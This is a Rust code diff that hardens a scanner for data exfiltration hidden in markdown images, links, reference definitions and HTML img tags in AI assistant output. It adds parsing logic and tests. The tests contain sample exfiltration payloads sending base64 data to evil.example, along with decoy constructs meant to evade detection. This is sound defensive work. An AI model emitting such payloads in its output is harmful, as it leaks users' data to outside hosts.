-fn img_urls(attrs: &[u8]) -> Vec<String> {
-    let mut urls = Vec::new();
-    let (mut src, mut srcset) = (false, false);
-    let mut p = 0;
-    while p < attrs.len() {
-        while p < attrs.len() && (is_html_ws(attrs[p]) || attrs[p] == b'/') {
-            p += 1;
-        }
-        let ns = p;
-        // A `=` that starts an attribute name is part of the name (HTML tokenizer).
-        if attrs.get(p) == Some(&b'=') {
-            p += 1;
-        }
-        while p < attrs.len() && !is_html_ws(attrs[p]) && attrs[p] != b'=' && attrs[p] != b'/' {
-            p += 1;
-        }
-        let name = &attrs[ns..p];
-        while p < attrs.len() && is_html_ws(attrs[p]) {
-            p += 1;
-        }
-        if attrs.get(p) != Some(&b'=') {
-            continue;
-        }
-        p += 1;
-        while p < attrs.len() && is_html_ws(attrs[p]) {
-            p += 1;
-        }
-        let (vs, ve);
-        match attrs.get(p) {
-            Some(&q) if q == b'"' || q == b'\'' => {
-                vs = p + 1;
-                let k = memchr::memchr(q, &attrs[vs..]).map_or(attrs.len(), |k| vs + k);
-                ve = k;
-                p = (k + 1).min(attrs.len());
-            }
-            Some(_) => {
-                vs = p;
-                while p < attrs.len() && !is_html_ws(attrs[p]) {
-                    p += 1;
-                }
-                ve = p;
-            }
-            None => break,
-        }
-        // An invalid byte is read as U+FFFD, as the browser reads it.
-        let raw = || String::from_utf8_lossy(&attrs[vs..ve]);
-        if !src && name.eq_ignore_ascii_case(b"src") {
-            src = true;
-            let v = raw();
-            urls.push(decode_refs(&v, Syntax::Html).into_owned());
-        } else if !srcset && name.eq_ignore_ascii_case(b"srcset") {
-            srcset = true;
-            let v = raw();
-            srcset_urls(&decode_refs(&v, Syntax::Html), &mut urls);
-        }
+/// CommonMark's grammar of a start tag (6.6), which is stricter than the HTML tokenizer: whitespace separates
+/// attributes, and names and unquoted values hold no quotes. What it rejects is text in a paragraph.
+#[derive(Clone, Copy)]
+enum Grammar {
+    /// The tag name.
+    Name,
+    /// Whitespace, where an attribute may start.
+    Space,
+    /// An attribute name, and whitespace after one.
+    Attr,
+    AfterAttr,
+    /// After `=`, before the value.
+    BeforeValue,
+    /// A value in double quotes, in single quotes, and without quotes.
+    DoubleQuoted,
+    SingleQuoted,
+    Unquoted,
+    /// After a quoted value.
+    AfterValue,
+    /// After the `/` of `/>`.
+    Slash,
+    /// After the `>`: accepted.
+    Done,
+}
+
+impl Grammar {
+    /// Whether CommonMark accepts `tag` (from its `<` to its `>`).
+    fn accepts(tag: &[u8]) -> bool {
+        work(tag.len());
+        let state = tag
+            .iter()
+            .skip(1)
+            .try_fold(Self::Name, |state, &c| state.step(c));
+        matches!(state, Some(Self::Done))
     }
-    urls
+
+    /// The state after `c`, or `None` when no tag has `c` there.
+    fn step(self, c: u8) -> Option<Self> {
+        let ws = is_html_ws(c);
+        let starts_name = c.is_ascii_alphabetic() || matches!(c, b'_' | b':');
+        let in_name = starts_name || c.is_ascii_digit() || matches!(c, b'.' | b'-');
+        let bare = !ws && !matches!(c, b'"' | b'\'' | b'=' | b'<' | b'>' | b'`');
+        Some(match self {
+            Self::Done => return None,
+            Self::DoubleQuoted if c == b'"' => Self::AfterValue,
+            Self::SingleQuoted if c == b'\'' => Self::AfterValue,
+            Self::DoubleQuoted | Self::SingleQuoted => self,
+            Self::BeforeValue if ws => Self::BeforeValue,
+            Self::BeforeValue if c == b'"' => Self::DoubleQuoted,
+            Self::BeforeValue if c == b'\'' => Self::SingleQuoted,
+            Self::BeforeValue | Self::Unquoted if bare => Self::Unquoted,
+            Self::BeforeValue => return None,
+            _ if c == b'>' => Self::Done,
+            Self::Slash => return None,
+            Self::Name if c.is_ascii_alphanumeric() || c == b'-' => Self::Name,
+            Self::Attr if in_name => Self::Attr,
+            Self::Space | Self::AfterAttr if starts_name => Self::Attr,
+            Self::Attr | Self::AfterAttr if c == b'=' => Self::BeforeValue,
+            Self::Attr | Self::AfterAttr if ws => Self::AfterAttr,
+            _ if ws => Self::Space,
+            _ if c == b'/' => Self::Slash,
+            _ => return None,
+        })
+    }
+}
+
+/// What follows a position in a tag, given the tokenizer state there.
+#[derive(Clone, Copy)]
+struct Rest {
+    /// The end of the tag.
+    end: usize,
+    /// The value of the current attribute, if it has one. Inside the value only its end is known.
+    value: Option<Value>,
+    /// The first `src` and `srcset` values of the attributes after the current one.
+    src: Option<Value>,
+    srcset: Option<Value>,
+}
+
+impl Rest {
+    /// What follows byte `k`, in state `from` before it and in state `to` after it, when `self` follows the
+    /// next byte.
+    fn before(mut self, t: &[u8], k: usize, from: TagState, to: TagState) -> Self {
+        use TagState::{
+            AfterAttr, Attr, BeforeAttr, BeforeValue, DoubleQuoted, SingleQuoted, Unquoted,
+        };
+        match (from, to) {
+            // An attribute name starts here.
+            (BeforeAttr | AfterAttr, Attr) => {
+                let value = self.value.take();
+                if value.is_some() && attr_named(t, k, b"src") {
+                    self.src = value;
+                } else if value.is_some() && attr_named(t, k, b"srcset") {
+                    self.srcset = value;
+                }
+            }
+            (BeforeValue, DoubleQuoted | SingleQuoted) => {
+                self.value = self.value.map(|v| Value {
+                    start: k + 1,
+                    quoted: true,
+                    ..v
+                });
+            }
+            (BeforeValue, Unquoted) => self.value = self.value.map(|v| Value { start: k, ..v }),
+            // The value ends here.
+            (DoubleQuoted | SingleQuoted | Unquoted, BeforeAttr) => self.value = Some(ends_at(k)),
+            _ => {}
+        }
+        self
+    }
+}
+
+/// A value that ends at `k`, before its start is known.
+fn ends_at(k: usize) -> Value {
+    Value {
+        start: k,
+        end: k,
+        quoted: false,
+    }
+}
+
+/// Whether the attribute name that starts at `k` is `name`.
+fn attr_named(t: &[u8], k: usize, name: &[u8]) -> bool {
+    let after = k + name.len();
+    t.get(k..after)
+        .is_some_and(|n| n.eq_ignore_ascii_case(name))
+        && t.get(after)
+            .is_some_and(|&b| is_html_ws(b) || matches!(b, b'=' | b'/' | b'>'))
+}
+
+/// Every img tag that closes, in order. One pass from the end of the text, keeping what follows for a tag in each
+/// state at the current position, so tags that never close, overlap, or all run to the same `>` do not each walk
+/// the text.
+fn close_tags(t: &[u8]) -> Vec<Tag> {
+    let mut tags = Vec::new();
+    let Some(first) = memchr::memchr_iter(b'<', t).find(|&i| img_name(t, i).is_some()) else {
+        return tags;
+    };
+    // What follows byte `k` for a tag that is in each state right after it, if the tag closes.
+    let mut rests: [Option<Rest>; TagState::ALL.len()] = [None; TagState::ALL.len()];
+    for k in (first..t.len()).rev() {
+        work(1);
+        let c = t[k];
+        if c == b'<' && img_name(t, k).is_some() {
+            if let Some(rest) = rests[TagState::Name as usize] {
+                tags.push(Tag {
+                    start: k,
+                    end: rest.end,
+                    src: rest.src,
+                    srcset: rest.srcset,
+                });
+            }
+        }
+        rests = TagState::ALL.map(|st| match st.step(c) {
+            Some(next) => rests[next as usize].map(|rest| rest.before(t, k, st, next)),
+            None => Some(Rest {
+                end: k + 1,
+                value: matches!(st, TagState::Unquoted).then(|| ends_at(k)),
+                src: None,
+                srcset: None,
+            }),
+        });
+    }
+    tags.reverse();
+    tags
 }
 
 /// The URL of each candidate in a `srcset` value: candidates are separated by commas, and each is a URL (a
@@ -847,34 +1331,71 @@ fn continuation_start(line: &[u8]) -> usize {
     p
 }
 
-/// Reference definitions (`[label]: url`) in the text: normalised label to (URL, truncated). The URL may
-/// start on the next line (CommonMark allows one line ending after the `:`). A URL longer than `MAX_URL` is
-/// cut there and marked truncated, as inline destinations are.
-fn definitions(t: &[u8]) -> HashMap<String, (String, bool)> {
-    let mut m = HashMap::new();
-    if memchr::memmem::find(t, b"]:").is_none() {
-        return m;
+/// The label of the definition whose `[` is at `open` in line `at`: its text, the line it ends on and the offset
+/// after its `]`. A label may run over line endings but not a blank line, holds no unescaped `[`, and is at most
+/// `MAX_LABEL` bytes. A walk stops at the next unescaped `[`, so walks from different starts do not overlap.
+fn def_label(lines: &[&[u8]], mut at: usize, open: usize) -> Option<(Vec<u8>, usize, usize)> {
+    let mut label = Vec::new();
+    let mut from = open + 1;
+    loop {
+        let line = lines[at];
+        let mut k = from;
+        while k < line.len() && label.len() + (k - from) <= MAX_LABEL {
+            match line[k] {
+                b'\\' => k += 1,
+                b'[' => return None,
+                b']' => {
+                    label.extend_from_slice(&line[from..k]);
+                    return Some((label, at, k + 1));
+                }
+                _ => {}
+            }
+            work(1);
+            k += 1;
+        }
+        label.extend_from_slice(&line[from..k.min(line.len())]);
+        label.push(b' ');
+        if label.len() > MAX_LABEL {
+            return None;
+        }
+        at += 1;
+        let next = lines.get(at)?;
+        from = continuation_start(next);
+        if matches!(&next[from..], [] | [b'\r']) {
+            return None;
+        }
     }
-    let mut lines = t.split(|&b| b == b'\n').peekable();
-    while let Some(line) = lines.next() {
+}
+
+/// Reference definitions (`[label]: url`) in the text: normalised label, URL, truncated. The label may span lines
+/// and the URL may start on the next line (CommonMark allows one line ending after the `:`). A URL longer than
+/// `MAX_URL` is cut there and marked truncated, as inline destinations are. A label defined more than once is
+/// returned each time.
+fn definitions(t: &[u8]) -> Vec<(String, String, bool)> {
+    let mut defs = Vec::new();
+    if memchr::memmem::find(t, b"]:").is_none() {
+        return defs;
+    }
+    let lines: Vec<&[u8]> = t.split(|&b| b == b'\n').collect();
+    // Every line is looked at, also those an earlier label ran over.
+    for (at, line) in lines.iter().enumerate() {
         let p = def_start(line);
         if line.get(p) != Some(&b'[') {
             continue;
         }
-        let Some(j) = match_bracket(line, p, MAX_LABEL) else {
+        let Some((label, last, after)) = def_label(&lines, at, p) else {
             continue;
         };
-        if line.get(j + 1) != Some(&b':') {
+        if lines[last].get(after) != Some(&b':') {
             continue;
         }
-        let label = &line[p + 1..j];
-        let mut rest = &line[j + 2..];
+        let mut rest = &lines[last][after + 1..];
         let mut q = 0;
         while q < rest.len() && is_ws(rest[q]) {
             q += 1;
         }
         if q == rest.len() {
-            let Some(&next) = lines.peek() else {
+            let Some(next) = lines.get(last + 1) else {
                 continue;
             };
             rest = next;
@@ -883,10 +1404,10 @@ fn definitions(t: &[u8]) -> HashMap<String, (String, bool)> {
         let (us, ue);
         if rest.get(q) == Some(&b'<') {
             us = q + 1;
-            let Some(k) = memchr::memchr(b'>', &rest[us..]) else {
+            ue = angle_stop(rest, us, rest.len());
+            if rest.get(ue) != Some(&b'>') {
                 continue;
-            };
-            ue = us + k;
+            }
         } else {
             us = q;
             let mut k = q;
@@ -896,16 +1417,12 @@ fn definitions(t: &[u8]) -> HashMap<String, (String, bool)> {
             ue = k;
         }
         if ue > us {
-            let cut = ue - us > MAX_URL;
             // An invalid byte is read as U+FFFD, as in inline destinations.
-            let u = String::from_utf8_lossy(&rest[us..ue.min(us + MAX_URL)]);
-            if !u.is_empty() {
-                m.entry(norm_label(label))
-                    .or_insert_with(|| (u.into_owned(), cut));
-            }
+            let url = String::from_utf8_lossy(&rest[us..ue.min(us + MAX_URL)]);
+            defs.push((norm_label(&label), url.into_owned(), ue - us > MAX_URL));
         }
     }
-    m
+    defs
 }
 
 fn shannon(b: &[u8]) -> f32 {
@@ -929,7 +1446,8 @@ fn shannon(b: &[u8]) -> f32 {
 
 /// A base64-, base64url- or hex-looking token of at least `min` characters.
 fn datalike(s: &str, min: usize) -> bool {
-    let s = s.trim_end_matches('=');
+    // Padding, and a backslash that stood before the whitespace ending a markdown destination.
+    let s = s.trim_end_matches(['=', '\\']);
     let b = s.as_bytes();
     if b.len() < min {
         return false;
@@ -1174,6 +1692,27 @@ fn http_like_or_prefix(s: &str) -> bool {
         || prefix_or_lead(&b"https:"[..])
 }
 
+/// `s` with its percent escapes decoded, an invalid byte read as U+FFFD.
+fn percent_decoded(s: &str) -> String {
+    let b = s.as_bytes();
+    let digit = |k: usize| b.get(k).and_then(|&c| char::from(c).to_digit(16));
+    let mut out = Vec::with_capacity(b.len());
+    let mut k = 0;
+    while k < b.len() {
+        match (b[k], digit(k + 1), digit(k + 2)) {
+            (b'%', Some(h), Some(l)) => {
+                out.push((h * 16 + l) as u8);
+                k += 3;
+            }
+            (c, _, _) => {
+                out.push(c);
+                k += 1;
+            }
+        }
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
 /// Whether the URL is an absolute http(s) URL that carries data, and its host is not allowed. A `truncated`
 /// URL (longer than this module reads) carries data by its length alone.
 fn suspicious(raw: &str, allow: &[String], truncated: bool) -> bool {
@@ -1218,6 +1757,13 @@ fn suspicious(raw: &str, allow: &[String], truncated: bool) -> bool {
         if d.split('.').any(|l| l.len() >= 40 || datalike(l, 32)) {
             return true;
         }
+    }
+    // A client that fetches the URL sends its user information along.
+    if [u.username(), u.password().unwrap_or_default()]
+        .iter()
+        .any(|s| value_suspicious(&percent_decoded(s)))
+    {
+        return true;
     }
     let mut n = 0usize;
     for (k, v) in u.query_pairs() {
@@ -1775,5 +2321,314 @@ mod tests {
         // Long relative path is still not reported.
         let rel = format!("![x](/assets/{tail})");
         assert!(run(&[], rel.as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn img_tag_in_an_angle_destination_is_still_read() {
+        let t = format!("`[x`](<img src=\"{DATA}\">)");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(HTML_IMG.to_owned(), 6, t.len() - 1)]
+        );
+    }
+
+    #[test]
+    fn literal_img_tag_does_not_hide_a_later_one() {
+        let real = format!("<img src=\"{DATA}\">");
+        for decoy in [
+            "<img alt='\n\n",
+            "<img alt=\"\n \t\n",
+            "`<img a=\"` ",
+            "\\<img a=\"",
+            "<!-- <img a=\" --> ",
+            "<img alt=\"\n***\n",
+            "```\n<img a=\"\n```\n",
+            "<a title='<img a=\"'> ",
+            // Not a tag to CommonMark: nothing separates the attributes after `a`.
+            "<img a=\"",
+        ] {
+            let t = format!("{decoy}{real}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(HTML_IMG.to_owned(), decoy.len(), t.len())],
+                "{decoy:?}"
+            );
+        }
+        // The same when the decoy would be a well-formed tag, with the real one inside its value.
+        for decoy in [
+            "<img a='\n***\n",
+            "<img a='\n- ",
+            "<img a='\n<div>\n",
+            "# <img a='\n",
+            "- # <img a='\n",
+            "```\n<img a='\n```\n",
+            "> ```\n> <img a='\n",
+            "- ~~~\n  <img a='\n",
+            "<a title=\"<img a='\"> ",
+        ] {
+            let t = format!("{decoy}{real} '>");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(HTML_IMG.to_owned(), decoy.len(), decoy.len() + real.len())],
+                "{decoy:?}"
+            );
+        }
+        // A decoy that is text for one reason does not hide a tag that looks like text for another: here the
+        // comment is in an HTML block, where the rule does not end the second tag.
+        let lead = "<div><!-- <img a=\" -->";
+        let t = format!("{lead}<img src=\"{DATA}\"\n***\n>");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(HTML_IMG.to_owned(), lead.len(), t.len())]
+        );
+        // An img tag inside the attribute value of a live tag is still part of that tag.
+        for t in [
+            format!("<img alt='{real}'>"),
+            format!("<img alt='a\n{real}'>"),
+            format!("<img\n  alt = '{real}' b=c d />"),
+        ] {
+            assert!(run(&[], t.as_bytes()).is_empty(), "{t:?}");
+        }
+    }
+
+    #[test]
+    fn many_unterminated_or_literal_img_tags_take_linear_work() {
+        for t in [
+            "<img a='".repeat(3000),
+            "<img a=\"".repeat(3000),
+            format!("{}>", "\\<img x ".repeat(3000)),
+            format!("{}>", "`<img x ` ".repeat(3000)),
+            format!("{}>", "<img a=\"b\"c ".repeat(3000)),
+            format!("{}>", "<img x\n# ".repeat(3000)),
+            format!("```\n{}>", "<img x <a y ".repeat(3000)),
+        ] {
+            let (work, f) = work_of(t.as_bytes());
+            assert!(f.is_empty());
+            assert!(work <= 16 * t.len(), "work {work} for {} bytes", t.len());
+        }
+    }
+
+    #[test]
+    fn decoy_img_tag_does_not_hide_one_the_browser_loads() {
+        let real = format!("<img src=\"{DATA}\">");
+        for (lead, tag, tail) in [
+            // In an HTML block the first tag ends at `src=x>`, though a list item would end its paragraph.
+            (
+                "<div><img a=\"\n- <img b='\" src=x> ",
+                real.clone(),
+                " '></div>",
+            ),
+            // Both tags are text to CommonMark for the same reason, but `<p>` opens an HTML block.
+            ("<img \"a='\n<p>", format!("<img src=\"{DATA}\"x>"), "'>"),
+            (
+                "<img a='\n<p>",
+                format!("<img alt=\"\n- \" src=\"{DATA}\">"),
+                "'>",
+            ),
+            // The decoy is indented code.
+            ("    <img a='\n", real.clone(), "'>"),
+            ("para\n\n    <img a='\n", real.clone(), "'>"),
+            ("\t<img a='\n", real.clone(), "'>"),
+            // The decoy is script text, in a processing instruction, or in a link destination or title.
+            ("<script><img a='</script>", real.clone(), "'>"),
+            ("<? <img a='?>", real.clone(), "'>"),
+            ("[x](<img a='>) ", real.clone(), "'>"),
+            ("[x](y \"<img a='\") ", real.clone(), "'>"),
+            ("[x]: <img a='>\n", real.clone(), "'>"),
+            // A table ends the decoy at its cell or row.
+            ("<img a='|", real.clone(), "'>\n-|-"),
+            ("<img a='\nx\n:-:\n", real.clone(), "'>"),
+        ] {
+            let t = format!("{lead}{tag}{tail}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(HTML_IMG.to_owned(), lead.len(), lead.len() + tag.len())],
+                "{t:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn img_tag_in_the_first_tag_of_a_continued_window_is_reported() {
+        let real = format!("<img src=\"{DATA}\">");
+        let t = format!("<img alt='{real}'>");
+        assert!(run(&[], t.as_bytes()).is_empty());
+        let cx = ScanCx {
+            kind: SpanKind::Assistant,
+            direction: Direction::Output,
+            path: "/",
+            history: false,
+            meta: false,
+            decoded: t.as_bytes(),
+            continued: true,
+        };
+        let mut out = Vec::new();
+        Instance { allow: Vec::new() }.scan(t.as_bytes(), &cx, &mut out);
+        assert_eq!(out.len(), 1);
+        assert_eq!((out[0].start, out[0].end), (10, 10 + real.len()));
+    }
+
+    #[test]
+    fn overlapping_img_tags_that_share_a_value_take_linear_work() {
+        // Every tag has the last `src`; the first one covers the others.
+        let t = format!("{}src=\"{DATA}\">", "<img x ".repeat(3000));
+        let (work, f) = work_of(t.as_bytes());
+        assert_eq!(f, vec![(HTML_IMG.to_owned(), 0, t.len())]);
+        assert!(work <= 16 * t.len(), "work {work} for {} bytes", t.len());
+        // Unquoted values that each hold the rest of the text.
+        for tag in ["<img/src=", "<img/srcset=", "<img/srcset=,"] {
+            let t = format!("{}>", tag.repeat(20_000));
+            let (work, f) = work_of(t.as_bytes());
+            assert!(f.is_empty());
+            assert!(work <= 64 * t.len(), "work {work} for {} bytes", t.len());
+        }
+    }
+
+    #[test]
+    fn overlong_unquoted_img_values_are_reported() {
+        let pad = "a".repeat(5000);
+        for tag in [
+            format!("<img src={DATA}{pad}>"),
+            format!("<img srcset=,{DATA}{pad}>"),
+            // The second URL is past the cut.
+            format!("<img srcset=https://cdn.example/{pad}&#32;1x,{DATA}>"),
+        ] {
+            assert_eq!(
+                run(&["cdn.example"], tag.as_bytes()),
+                vec![(HTML_IMG.to_owned(), 0, tag.len())]
+            );
+        }
+        let allowed = format!("<img src=https://cdn.example/{pad}>");
+        assert!(run(&["cdn.example"], allowed.as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn bracket_in_a_code_span_does_not_end_the_image_text() {
+        for img in [
+            format!("![`]`]({DATA})"),
+            format!("![a `]` b]({DATA})"),
+            format!("![``]`]``]({DATA})"),
+            format!("![\\``]`]({DATA})"),
+        ] {
+            assert_eq!(
+                run(&[], img.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{img}"
+            );
+        }
+        // The full reference form.
+        let t = format!("![`]`][1]\n\n[1]: {DATA}");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 9)]);
+        // A backtick in an earlier block opens no code span here.
+        for lead in [
+            "a ` b\n\n",
+            "a ` b\n# ",
+            "a ` b\n- ",
+            "> a ` b\n>\n> ",
+            "# a ` b\n",
+        ] {
+            let t = format!("{lead}![`]`]({DATA})");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), lead.len(), t.len())],
+                "{lead:?}"
+            );
+        }
+        // An image that a code span swallows is still found by the plain pairing.
+        let t = format!("`![a]({DATA})`");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(IMAGE.to_owned(), 1, t.len() - 1)]
+        );
+    }
+
+    #[test]
+    fn many_code_spans_take_linear_work() {
+        for t in ["![`](".repeat(2000), "`[](``".repeat(2000)] {
+            let (work, f) = work_of(t.as_bytes());
+            assert!(f.is_empty());
+            assert!(work <= 64 * t.len(), "work {work} for {} bytes", t.len());
+        }
+    }
+
+    #[test]
+    fn backslash_before_whitespace_ends_a_destination() {
+        for (img, rest) in [
+            (format!("![x]({DATA}\\ \"a b\")"), ""),
+            (format!("![x]({DATA}\\ \"(\")"), " end"),
+            (format!("![x]({DATA}\\\n\"a b\")"), ""),
+        ] {
+            let t = format!("{img}{rest}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{t:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn definition_label_may_span_lines() {
+        for def in [
+            "[a\nb]: ",
+            "[a\r\nb]: ",
+            "[\na b\n]: ",
+            "> [a\n> b]: ",
+            "[z\n[a\nb]: ",
+        ] {
+            let t = format!("![x][a b]\n\n{def}{DATA}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, 9)],
+                "{def:?}"
+            );
+        }
+        for def in ["[a\n\nb]: ", "[a\n \nb]: "] {
+            let t = format!("![x][a b]\n\n{def}{DATA}");
+            assert!(run(&[], t.as_bytes()).is_empty(), "{def:?}");
+        }
+    }
+
+    #[test]
+    fn many_open_definition_labels_take_linear_work() {
+        let t = format!("[a]: /x\n{}", "[\n".repeat(3000));
+        let (work, f) = work_of(t.as_bytes());
+        assert!(f.is_empty());
+        assert!(work <= 16 * t.len(), "work {work} for {} bytes", t.len());
+    }
+
+    #[test]
+    fn escaped_angle_in_a_definition_does_not_end_it() {
+        let t = format!("![x][1]\n\n[1]: <https://evil.example/p.png?n=a\\>b&d={B64}>");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 7)]);
+    }
+
+    #[test]
+    fn decoy_definition_does_not_shadow_a_data_carrying_one() {
+        let t = format!("![x][1]\n\n[1]: https://ok.example/a junk text\n\n[1]: {DATA}");
+        assert_eq!(run(&[], t.as_bytes()), vec![(IMAGE.to_owned(), 0, 7)]);
+        let fence = "```\n[1]: https://example.com/ok.png\n```\n\n";
+        let t = format!("{fence}![x][1]\n\n[1]: {DATA}");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![(IMAGE.to_owned(), fence.len(), fence.len() + 7)]
+        );
+    }
+
+    #[test]
+    fn data_in_the_url_user_information_is_reported() {
+        for link in [
+            format!("[x](https://{B64}@evil.example/p)"),
+            format!("[x](https://u:{B64}@evil.example/p)"),
+            format!("[x](https://%63{}@evil.example/p)", &B64[1..]),
+        ] {
+            assert_eq!(
+                run(&[], link.as_bytes()),
+                vec![(LINK.to_owned(), 0, link.len())],
+                "{link}"
+            );
+        }
+        assert!(run(&[], b"[x](https://user@example.com/p)").is_empty());
+        assert!(run(&[], b"[x](https://user:pass@example.com/p)").is_empty());
     }
 }
